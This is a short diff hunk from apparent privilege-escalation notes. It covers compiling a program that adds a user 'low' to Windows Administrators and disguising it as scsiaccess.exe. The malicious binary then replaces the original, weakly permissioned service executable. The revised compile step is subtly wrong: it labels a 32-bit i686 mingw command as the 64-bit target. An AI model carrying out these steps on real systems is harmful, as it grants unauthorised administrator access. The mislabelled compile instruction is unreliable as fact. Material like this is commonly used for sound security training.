@@ -57,7 +57,8 @@ Create a useradd program to add a user "low" to Administrators
 * `}`
 
 Compile useradd.c to unsecure permission file to run in Windows
-* root@kali:~# i686-w64-mingw32-gcc -o scsiaccess.exe useradd.c
+* Windows 64-bit target: root@kali:~# i686-w64-mingw32-gcc -o scsiaccess.exe useradd.c
+* Windows 32-bit target: i686-w64-mingw32-gcc -o scsiaccess.exe useradd.c -lws2_32
 
 Replace the original scsiaccess.exe with evil scsiaccess.exe
 
